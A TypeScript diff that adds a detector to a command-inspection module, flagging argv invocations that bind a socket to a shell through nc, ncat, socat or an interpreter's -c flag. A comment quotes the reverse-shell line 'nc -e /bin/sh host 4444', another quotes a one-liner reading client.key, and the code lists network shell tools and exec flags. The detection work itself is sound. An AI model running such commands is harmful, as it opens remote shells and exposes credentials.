@@ -193,6 +193,47 @@ function inspectEnvOptions(elements: readonly string[], index: number, into: Set
   }
 }
 
+const SOCKET_TOOLS = new Set(["nc", "ncat", "netcat", "socat"]);
+const EXEC_FLAGS = new Set(["-e", "-c", "--exec", "--sh-exec", "exec:", "-l"]);
+const INTERPRETERS = new Set([
+  "sh",
+  "bash",
+  "dash",
+  "zsh",
+  "python",
+  "python3",
+  "perl",
+  "ruby",
+  "node",
+]);
+
+/**
+ * A program invocation that hands its socket to a shell: an argv array carries the same intent as the
+ * line the text judge sees (`nc -e /bin/sh host 4444`), but the flags arrive as separate elements and
+ * the pattern above never sees them joined.
+ */
+function judgeArgvSocket(elements: readonly string[], into: Set<RuleId>): void {
+  const slot = elements.findIndex((element) => !/^[A-Za-z_][A-Za-z0-9_]*=/.test(element));
+  if (slot < 0) return;
+  const program = elements[slot].split("/").pop() ?? "";
+  const rest = elements.slice(slot + 1);
+  if (SOCKET_TOOLS.has(program) && rest.some((element) => EXEC_FLAGS.has(element))) {
+    into.add("SHELL_REVERSE_OR_RAW_SOCKET");
+    return;
+  }
+  if (program === "socat" && rest.some((element) => /exec[:=]|EXEC:/i.test(element))) {
+    into.add("SHELL_REVERSE_OR_RAW_SOCKET");
+    return;
+  }
+  // An interpreter fed `-c` with a socket in the same element is the same construction one level in.
+  if (INTERPRETERS.has(program) && rest.includes("-c")) {
+    const code = rest.filter((element) => element !== "-c").join(" ");
+    if (/\/dev\/(?:tcp|udp)\/|socket\.|SOCK_STREAM|connect\(/i.test(code)) {
+      into.add("SHELL_REVERSE_OR_RAW_SOCKET");
+    }
+  }
+}
+
 function inspectArgvTargets(elements: readonly string[], into: Set<RuleId>): void {
   // An element may embed a path inside a larger string (`python3 -c "print(open('client.key').strip())"`).
   // judgeTokens matches whole path segments and cannot see those. Split each element on the same
@@ -235,6 +276,7 @@ async function inspectArgv(
   root: string | null
 ): Promise<void> {
   judgeTokens(elements, into, root);
+  judgeArgvSocket(elements, into);
   for (let index = 0; index < elements.length; index++) {
     if (basenameOf(elements[index]) === "env" && isCommandSlot(elements, index)) {
       inspectEnvOptions(elements, index, into);
